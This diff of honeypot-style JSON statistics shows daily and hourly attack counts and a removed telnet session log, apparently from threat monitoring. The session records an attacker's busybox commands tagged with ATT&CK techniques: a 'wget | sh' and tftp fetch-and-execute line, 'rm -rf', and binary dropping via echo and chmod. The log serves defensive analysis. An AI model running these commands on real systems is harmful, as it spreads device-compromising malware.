+      "at": "2026-12-01T16:16:18Z",
+      "count": 16635,
       "partial": false
     },
     {
-      "at": "2026-12-03T09:45:23Z",
-      "count": 11397,
+      "at": "2026-12-02T16:16:18Z",
+      "count": 15416,
       "partial": false
     },
     {
-      "at": "2026-12-04T09:45:23Z",
-      "count": 14389,
+      "at": "2026-12-03T16:16:18Z",
+      "count": 12314,
       "partial": false
     },
     {
-      "at": "2026-12-05T09:45:23Z",
-      "count": 16090,
+      "at": "2026-12-04T16:16:18Z",
+      "count": 17780,
       "partial": false
     },
     {
-      "at": "2026-12-06T09:45:23Z",
-      "count": 35235,
+      "at": "2026-12-05T16:16:18Z",
+      "count": 16664,
       "partial": false
     },
     {
-      "at": "2026-12-07T09:45:23Z",
-      "count": 17682,
+      "at": "2026-12-06T16:16:18Z",
+      "count": 31239,
       "partial": false
     },
     {
-      "at": "2026-12-08T09:45:23Z",
-      "count": 20385,
+      "at": "2026-12-07T16:16:18Z",
+      "count": 21378,
       "partial": false
     },
     {
-      "at": "2026-12-09T09:45:23Z",
-      "count": 13977,
+      "at": "2026-12-08T16:16:18Z",
+      "count": 15386,
       "partial": false
     },
     {
-      "at": "2026-12-10T09:45:23Z",
-      "count": 49248,
+      "at": "2026-12-09T16:16:18Z",
+      "count": 16101,
       "partial": false
     },
     {
-      "at": "2026-12-11T09:45:23Z",
-      "count": 90927,
+      "at": "2026-12-10T16:16:18Z",
+      "count": 70889,
       "partial": false
     },
     {
-      "at": "2026-12-12T09:45:23Z",
-      "count": 104925,
+      "at": "2026-12-11T16:16:18Z",
+      "count": 92983,
       "partial": false
     },
     {
-      "at": "2026-12-13T09:45:23Z",
-      "count": 121735,
+      "at": "2026-12-12T16:16:18Z",
+      "count": 113210,
       "partial": false
     },
     {
-      "at": "2026-12-14T09:45:23Z",
-      "count": 87472,
+      "at": "2026-12-13T16:16:18Z",
+      "count": 109808,
       "partial": false
     },
     {
-      "at": "2026-12-15T09:45:23Z",
-      "count": 101116,
+      "at": "2026-12-14T16:16:18Z",
+      "count": 97901,
       "partial": false
     },
     {
-      "at": "2026-12-16T09:45:23Z",
-      "count": 119749,
+      "at": "2026-12-15T16:16:18Z",
+      "count": 97392,
       "partial": false
     },
     {
-      "at": "2026-12-17T09:45:23Z",
-      "count": 112883,
+      "at": "2026-12-16T16:16:18Z",
+      "count": 120831,
       "partial": false
     },
     {
-      "at": "2026-12-18T09:45:23Z",
-      "count": 138605,
+      "at": "2026-12-17T16:16:18Z",
+      "count": 120196,
       "partial": false
     },
     {
-      "at": "2026-12-19T09:45:23Z",
-      "count": 149439,
+      "at": "2026-12-18T16:16:18Z",
+      "count": 133259,
       "partial": false
     },
     {
-      "at": "2026-12-20T09:45:23Z",
-      "count": 103938,
+      "at": "2026-12-19T16:16:18Z",
+      "count": 152261,
       "partial": false
     },
     {
-      "at": "2026-12-21T09:45:23Z",
-      "count": 105888,
+      "at": "2026-12-20T16:16:18Z",
+      "count": 92393,
       "partial": false
     },
     {
-      "at": "2026-12-22T09:45:23Z",
-      "count": 86153,
+      "at": "2026-12-21T16:16:18Z",
+      "count": 105097,
       "partial": false
     },
     {
-      "at": "2026-12-23T09:45:23Z",
-      "count": 93727,
+      "at": "2026-12-22T16:16:18Z",
+      "count": 92774,
       "partial": false
     },
     {
-      "at": "2026-12-24T09:45:23Z",
-      "count": 94073,
+      "at": "2026-12-23T16:16:18Z",
+      "count": 81805,
       "partial": false
     },
     {
-      "at": "2026-12-25T09:45:23Z",
-      "count": 91567,
+      "at": "2026-12-24T16:16:18Z",
+      "count": 110338,
+      "partial": false
+    },
+    {
+      "at": "2026-12-25T16:16:18Z",
+      "count": 73179,
       "partial": false
     }
   ],
   "hourly": [
     {
-      "at": "2026-12-24T10:45:23Z",
-      "count": 2703,
+      "at": "2026-12-24T17:16:18Z",
+      "count": 3889,
       "partial": false
     },
     {
-      "at": "2026-12-24T11:45:23Z",
-      "count": 2884,
+      "at": "2026-12-24T18:16:18Z",
+      "count": 2627,
       "partial": false
     },
     {
-      "at": "2026-12-24T12:45:23Z",
-      "count": 2888,
+      "at": "2026-12-24T19:16:18Z",
+      "count": 5595,
       "partial": false
     },
     {
-      "at": "2026-12-24T13:45:23Z",
-      "count": 3104,
+      "at": "2026-12-24T20:16:18Z",
+      "count": 5245,
       "partial": false
     },
     {
-      "at": "2026-12-24T14:45:23Z",
-      "count": 2569,
+      "at": "2026-12-24T21:16:18Z",
+      "count": 4014,
       "partial": false
     },
     {
-      "at": "2026-12-24T15:45:23Z",
-      "count": 3961,
+      "at": "2026-12-24T22:16:18Z",
+      "count": 3081,
       "partial": false
     },
     {
-      "at": "2026-12-24T16:45:23Z",
-      "count": 3150,
+      "at": "2026-12-24T23:16:18Z",
+      "count": 3597,
       "partial": false
     },
     {
-      "at": "2026-12-24T17:45:23Z",
-      "count": 3530,
+      "at": "2026-12-25T00:16:18Z",
+      "count": 2700,
       "partial": false
     },
     {
-      "at": "2026-12-24T18:45:23Z",
-      "count": 3096,
+      "at": "2026-12-25T01:16:18Z",
+      "count": 2842,
       "partial": false
     },
     {
-      "at": "2026-12-24T19:45:23Z",
-      "count": 6079,
+      "at": "2026-12-25T02:16:18Z",
+      "count": 2416,
       "partial": false
     },
     {
-      "at": "2026-12-24T20:45:23Z",
-      "count": 4753,
+      "at": "2026-12-25T03:16:18Z",
+      "count": 3015,
       "partial": false
     },
     {
-      "at": "2026-12-24T21:45:23Z",
-      "count": 3338,
+      "at": "2026-12-25T04:16:18Z",
+      "count": 4858,
       "partial": false
     },
     {
-      "at": "2026-12-24T22:45:23Z",
-      "count": 3729,
+      "at": "2026-12-25T05:16:18Z",
+      "count": 6052,
       "partial": false
     },
     {
-      "at": "2026-12-24T23:45:23Z",
-      "count": 2755,
+      "at": "2026-12-25T06:16:18Z",
+      "count": 5031,
       "partial": false
     },
     {
-      "at": "2026-12-25T00:45:23Z",
-      "count": 2959,
+      "at": "2026-12-25T07:16:18Z",
+      "count": 5649,
       "partial": false
     },
     {
-      "at": "2026-12-25T01:45:23Z",
-      "count": 3126,
+      "at": "2026-12-25T08:16:18Z",
+      "count": 6120,
       "partial": false
     },
     {
-      "at": "2026-12-25T02:45:23Z",
-      "count": 2086,
+      "at": "2026-12-25T09:16:18Z",
+      "count": 10808,
       "partial": false
     },
     {
-      "at": "2026-12-25T03:45:23Z",
-      "count": 3609,
+      "at": "2026-12-25T10:16:18Z",
+      "count": 9400,
       "partial": false
     },
     {
-      "at": "2026-12-25T04:45:23Z",
-      "count": 5855,
+      "at": "2026-12-25T11:16:18Z",
+      "count": 9292,
       "partial": false
     },
     {
-      "at": "2026-12-25T05:45:23Z",
-      "count": 5258,
+      "at": "2026-12-25T12:16:18Z",
+      "count": 2408,
       "partial": false
     },
     {
-      "at": "2026-12-25T06:45:23Z",
-      "count": 5537,
+      "at": "2026-12-25T13:16:18Z",
+      "count": 2780,
       "partial": false
     },
     {
-      "at": "2026-12-25T07:45:23Z",
-      "count": 5945,
+      "at": "2026-12-25T14:16:18Z",
+      "count": 2938,
       "partial": false
     },
     {
-      "at": "2026-12-25T08:45:23Z",
-      "count": 8356,
+      "at": "2026-12-25T15:16:18Z",
+      "count": 2785,
       "partial": false
     },
     {
-      "at": "2026-12-25T09:45:23Z",
-      "count": 9988,
+      "at": "2026-12-25T16:16:18Z",
+      "count": 3637,
       "partial": false
     },
     {
-      "at": "2026-12-25T10:45:23Z",
-      "count": 10433,
+      "at": "2026-12-25T17:16:18Z",
+      "count": 3354,
       "partial": false
     },
     {
-      "at": "2026-12-25T11:45:23Z",
-      "count": 4721,
+      "at": "2026-12-25T18:16:18Z",
+      "count": 3451,
       "partial": false
     },
     {
-      "at": "2026-12-25T12:45:23Z",
-      "count": 2225,
+      "at": "2026-12-25T19:16:18Z",
+      "count": 3027,
       "partial": false
     },
     {
-      "at": "2026-12-25T13:45:23Z",
-      "count": 3287,
+      "at": "2026-12-25T20:16:18Z",
+      "count": 3082,
       "partial": false
     },
     {
-      "at": "2026-12-25T14:45:23Z",
-      "count": 3378,
+      "at": "2026-12-25T21:16:18Z",
+      "count": 5521,
       "partial": false
     },
     {
-      "at": "2026-12-25T15:45:23Z",
-      "count": 2976,
+      "at": "2026-12-25T22:16:18Z",
+      "count": 3919,
       "partial": false
     },
     {
-      "at": "2026-12-25T16:45:23Z",
-      "count": 3225,
+      "at": "2026-12-25T23:16:18Z",
+      "count": 3232,
       "partial": false
     },
     {
-      "at": "2026-12-25T17:45:23Z",
-      "count": 3850,
+      "at": "2026-12-26T00:16:18Z",
+      "count": 3441,
       "partial": false
     },
     {
-      "at": "2026-12-25T18:45:23Z",
-      "count": 3068,
+      "at": "2026-12-26T01:16:18Z",
+      "count": 1828,
       "partial": false
     },
     {
-      "at": "2026-12-25T19:45:23Z",
-      "count": 2396,
+      "at": "2026-12-26T02:16:18Z",
+      "count": 2461,
       "partial": false
     },
     {
-      "at": "2026-12-25T20:45:23Z",
-      "count": 4916,
+      "at": "2026-12-26T03:16:18Z",
+      "count": 2944,
       "partial": false
     },
     {
-      "at": "2026-12-25T21:45:23Z",
-      "count": 5495,
+      "at": "2026-12-26T04:16:18Z",
+      "count": 3561,
       "partial": false
     },
     {
-      "at": "2026-12-25T22:45:23Z",
-      "count": 2735,
+      "at": "2026-12-26T05:16:18Z",
+      "count": 2957,
       "partial": false
     },
     {
-      "at": "2026-12-25T23:45:23Z",
-      "count": 3615,
+      "at": "2026-12-26T06:16:18Z",
+      "count": 2967,
       "partial": false
     },
     {
-      "at": "2026-12-26T00:45:23Z",
-      "count": 2381,
+      "at": "2026-12-26T07:16:18Z",
+      "count": 1738,
       "partial": false
     },
     {
-      "at": "2026-12-26T01:45:23Z",
-      "count": 2152,
+      "at": "2026-12-26T08:16:18Z",
+      "count": 2933,
       "partial": false
     },
     {
-      "at": "2026-12-26T02:45:23Z",
-      "count": 2803,
+      "at": "2026-12-26T09:16:18Z",
+      "count": 4160,
       "partial": false
     },
     {
-      "at": "2026-12-26T03:45:23Z",
-      "count": 3060,
+      "at": "2026-12-26T10:16:18Z",
+      "count": 1969,
       "partial": false
     },
     {
-      "at": "2026-12-26T04:45:23Z",
-      "count": 3573,
+      "at": "2026-12-26T11:16:18Z",
+      "count": 2059,
       "partial": false
     },
     {
-      "at": "2026-12-26T05:45:23Z",
-      "count": 2489,
+      "at": "2026-12-26T12:16:18Z",
+      "count": 2902,
       "partial": false
     },
     {
-      "at": "2026-12-26T06:45:23Z",
-      "count": 2329,
+      "at": "2026-12-26T13:16:18Z",
+      "count": 2695,
       "partial": false
     },
     {
-      "at": "2026-12-26T07:45:23Z",
-      "count": 2410,
+      "at": "2026-12-26T14:16:18Z",
+      "count": 1880,
       "partial": false
     },
     {
-      "at": "2026-12-26T08:45:23Z",
-      "count": 4062,
+      "at": "2026-12-26T15:16:18Z",
+      "count": 3461,
       "partial": false
     }
   ],
   "sessions": [
-    {
-      "country": "AU",
-      "ip": "59.102.92.x",
-      "service": "telnet",
-      "started_at": "2026-12-10T16:13:57Z",
-      "commands": [
-        {
-          "seq": 1,
-          "command": "enable",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:13:57Z"
-        },
-        {
-          "seq": 2,
-          "command": "system",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:13:57Z"
-        },
-        {
-          "seq": 3,
-          "command": "shell",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:13:57Z"
-        },
-        {
-          "seq": 4,
-          "command": "sh",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:13:57Z"
-        },
-        {
-          "seq": 5,
-          "command": "<program>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:13:57Z"
-        },
-        {
-          "seq": 6,
-          "command": "<program>; sh",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:13:57Z"
-        },
-        {
-          "seq": 7,
-          "command": "busybox",
-          "since_prev_ms": 2036,
-          "at": "2026-12-10T16:13:59Z"
-        },
-        {
-          "seq": 8,
-          "command": "<program> <text>",
-          "since_prev_ms": 2305,
-          "at": "2026-12-10T16:14:01Z",
-          "technique_id": "T1562.001",
-          "technique": "Impair Defenses: Disable or Modify Tools"
-        },
-        {
-          "seq": 9,
-          "command": "busybox echo > <path> && sh <path> && cd /tmp",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:01Z"
-        },
-        {
-          "seq": 10,
-          "command": "busybox echo > <path> && sh <path> && cd /var",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:01Z"
-        },
-        {
-          "seq": 11,
-          "command": "busybox echo > <path> && sh <path> && cd /var/run",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:01Z"
-        },
-        {
-          "seq": 12,
-          "command": "busybox echo > <path> && sh <path> && cd /var/tmp",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:01Z"
-        },
-        {
-          "seq": 13,
-          "command": "busybox echo > <path> && sh <path> && cd /dev",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:01Z"
-        },
-        {
-          "seq": 14,
-          "command": "busybox echo > <path> && sh <path> && cd /dev/shm",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:01Z"
-        },
-        {
-          "seq": 15,
-          "command": "busybox echo > <path> && sh <path> && cd /etc",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:01Z"
-        },
-        {
-          "seq": 16,
-          "command": "busybox echo > <path> && sh <path> && cd /mnt",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:01Z"
-        },
-        {
-          "seq": 17,
-          "command": "busybox echo > <path> && sh <path> && cd /usr",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:01Z"
-        },
-        {
-          "seq": 18,
-          "command": "busybox echo > <path> && sh <path> && cd /boot",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:01Z"
-        },
-        {
-          "seq": 19,
-          "command": "busybox echo > <path> && sh <path> && cd /home",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:01Z"
-        },
-        {
-          "seq": 20,
-          "command": "busybox",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:01Z"
-        },
-        {
-          "seq": 21,
-          "command": "rm -rf <file>",
-          "since_prev_ms": 1017,
-          "at": "2026-12-10T16:14:02Z",
-          "technique_id": "T1070.004",
-          "technique": "File Deletion"
-        },
-        {
-          "seq": 22,
-          "command": "busybox",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:02Z"
-        },
-        {
-          "seq": 23,
-          "command": "busybox wget <url> -O- | sh; busybox tftp -g <ip> -r <file> <text> | sh; busybox ftpget <ip> <file> && sh <file> ...",
-          "since_prev_ms": 2046,
-          "at": "2026-12-10T16:14:04Z",
-          "technique_id": "T1105",
-          "technique": "Ingress Tool Transfer"
-        },
-        {
-          "seq": 24,
-          "command": "busybox",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:04Z"
-        },
-        {
-          "seq": 25,
-          "command": "busybox",
-          "since_prev_ms": 2589,
-          "at": "2026-12-10T16:14:07Z"
-        },
-        {
-          "seq": 26,
-          "command": "busybox echo -ne <text> > <file>",
-          "since_prev_ms": 1947,
-          "at": "2026-12-10T16:14:09Z"
-        },
-        {
-          "seq": 27,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:09Z"
-        },
-        {
-          "seq": 28,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:09Z"
-        },
-        {
-          "seq": 29,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:09Z"
-        },
-        {
-          "seq": 30,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:09Z"
-        },
-        {
-          "seq": 31,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:09Z"
-        },
-        {
-          "seq": 32,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:09Z"
-        },
-        {
-          "seq": 33,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 333,
-          "at": "2026-12-10T16:14:09Z"
-        },
-        {
-          "seq": 34,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:09Z"
-        },
-        {
-          "seq": 35,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:09Z"
-        },
-        {
-          "seq": 36,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:09Z"
-        },
-        {
-          "seq": 37,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:09Z"
-        },
-        {
-          "seq": 38,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:09Z"
-        },
-        {
-          "seq": 39,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:09Z"
-        },
-        {
-          "seq": 40,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 335,
-          "at": "2026-12-10T16:14:09Z"
-        },
-        {
-          "seq": 41,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:09Z"
-        },
-        {
-          "seq": 42,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:09Z"
-        },
-        {
-          "seq": 43,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:09Z"
-        },
-        {
-          "seq": 44,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:09Z"
-        },
-        {
-          "seq": 45,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:09Z"
-        },
-        {
-          "seq": 46,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:09Z"
-        },
-        {
-          "seq": 47,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 337,
-          "at": "2026-12-10T16:14:10Z"
-        },
-        {
-          "seq": 48,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:10Z"
-        },
-        {
-          "seq": 49,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:10Z"
-        },
-        {
-          "seq": 50,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:10Z"
-        },
-        {
-          "seq": 51,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:10Z"
-        },
-        {
-          "seq": 52,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:10Z"
-        },
-        {
-          "seq": 53,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 335,
-          "at": "2026-12-10T16:14:10Z"
-        },
-        {
-          "seq": 54,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:10Z"
-        },
-        {
-          "seq": 55,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:10Z"
-        },
-        {
-          "seq": 56,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:10Z"
-        },
-        {
-          "seq": 57,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:10Z"
-        },
-        {
-          "seq": 58,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:10Z"
-        },
-        {
-          "seq": 59,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:10Z"
-        },
-        {
-          "seq": 60,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 334,
-          "at": "2026-12-10T16:14:10Z"
-        },
-        {
-          "seq": 61,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:10Z"
-        },
-        {
-          "seq": 62,
-          "command": "busybox echo -ne",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:10Z"
-        },
-        {
-          "seq": 63,
-          "command": ">> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:10Z"
-        },
-        {
-          "seq": 64,
-          "command": "busybox",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:10Z"
-        },
-        {
-          "seq": 65,
-          "command": "busybox chmod +x <file>; <program>; <program> <text>",
-          "since_prev_ms": 1200,
-          "at": "2026-12-10T16:14:11Z",
-          "technique_id": "T1059.004",
-          "technique": "Command and Scripting Interpreter: Unix Shell"
-        },
-        {
-          "seq": 66,
-          "command": "busybox",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:11Z"
-        },
-        {
-          "seq": 67,
-          "command": "busybox",
-          "since_prev_ms": 2038,
-          "at": "2026-12-10T16:14:14Z"
-        },
-        {
-          "seq": 68,
-          "command": "busybox echo -ne <text> > <file>",
-          "since_prev_ms": 2497,
-          "at": "2026-12-10T16:14:16Z"
-        },
-        {
-          "seq": 69,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:16Z"
-        },
-        {
-          "seq": 70,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:16Z"
-        },
-        {
-          "seq": 71,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:16Z"
-        },
-        {
-          "seq": 72,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:16Z"
-        },
-        {
-          "seq": 73,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:16Z"
-        },
-        {
-          "seq": 74,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:16Z"
-        },
-        {
-          "seq": 75,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 333,
-          "at": "2026-12-10T16:14:16Z"
-        },
-        {
-          "seq": 76,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:16Z"
-        },
-        {
-          "seq": 77,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:16Z"
-        },
-        {
-          "seq": 78,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:16Z"
-        },
-        {
-          "seq": 79,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:16Z"
-        },
-        {
-          "seq": 80,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:16Z"
-        },
-        {
-          "seq": 81,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:16Z"
-        },
-        {
-          "seq": 82,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 339,
-          "at": "2026-12-10T16:14:17Z"
-        },
-        {
-          "seq": 83,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:17Z"
-        },
-        {
-          "seq": 84,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:17Z"
-        },
-        {
-          "seq": 85,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:17Z"
-        },
-        {
-          "seq": 86,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:17Z"
-        },
-        {
-          "seq": 87,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:17Z"
-        },
-        {
-          "seq": 88,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:17Z"
-        },
-        {
-          "seq": 89,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 332,
-          "at": "2026-12-10T16:14:17Z"
-        },
-        {
-          "seq": 90,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:17Z"
-        },
-        {
-          "seq": 91,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:17Z"
-        },
-        {
-          "seq": 92,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:17Z"
-        },
-        {
-          "seq": 93,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:17Z"
-        },
-        {
-          "seq": 94,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:17Z"
-        },
-        {
-          "seq": 95,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 335,
-          "at": "2026-12-10T16:14:17Z"
-        },
-        {
-          "seq": 96,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:17Z"
-        },
-        {
-          "seq": 97,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:17Z"
-        },
-        {
-          "seq": 98,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:17Z"
-        },
-        {
-          "seq": 99,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:17Z"
-        },
-        {
-          "seq": 100,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:17Z"
-        },
-        {
-          "seq": 101,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:17Z"
-        },
-        {
-          "seq": 102,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 332,
-          "at": "2026-12-10T16:14:18Z"
-        },
-        {
-          "seq": 103,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:18Z"
-        },
-        {
-          "seq": 104,
-          "command": "busybox echo -ne",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:18Z"
-        },
-        {
-          "seq": 105,
-          "command": ">> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:18Z"
-        },
-        {
-          "seq": 106,
-          "command": "busybox",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:18Z"
-        },
-        {
-          "seq": 107,
-          "command": "busybox chmod +x <file>; <program>; <program> <text>",
-          "since_prev_ms": 1200,
-          "at": "2026-12-10T16:14:19Z",
-          "technique_id": "T1059.004",
-          "technique": "Command and Scripting Interpreter: Unix Shell"
-        },
-        {
-          "seq": 108,
-          "command": "busybox",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:19Z"
-        },
-        {
-          "seq": 109,
-          "command": "busybox",
-          "since_prev_ms": 2039,
-          "at": "2026-12-10T16:14:21Z"
-        },
-        {
-          "seq": 110,
-          "command": "busybox echo -ne <text> > <file>",
-          "since_prev_ms": 2506,
-          "at": "2026-12-10T16:14:23Z"
-        },
-        {
-          "seq": 111,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:23Z"
-        },
-        {
-          "seq": 112,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:23Z"
-        },
-        {
-          "seq": 113,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:23Z"
-        },
-        {
-          "seq": 114,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:23Z"
-        },
-        {
-          "seq": 115,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:23Z"
-        },
-        {
-          "seq": 116,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:23Z"
-        },
-        {
-          "seq": 117,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 334,
-          "at": "2026-12-10T16:14:24Z"
-        },
-        {
-          "seq": 118,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
-          "at": "2026-12-10T16:14:24Z"
-        },
-        {
-          "seq": 119,
-          "command": "busybox echo -ne <text> >> <file>",
-          "since_prev_ms": 0,
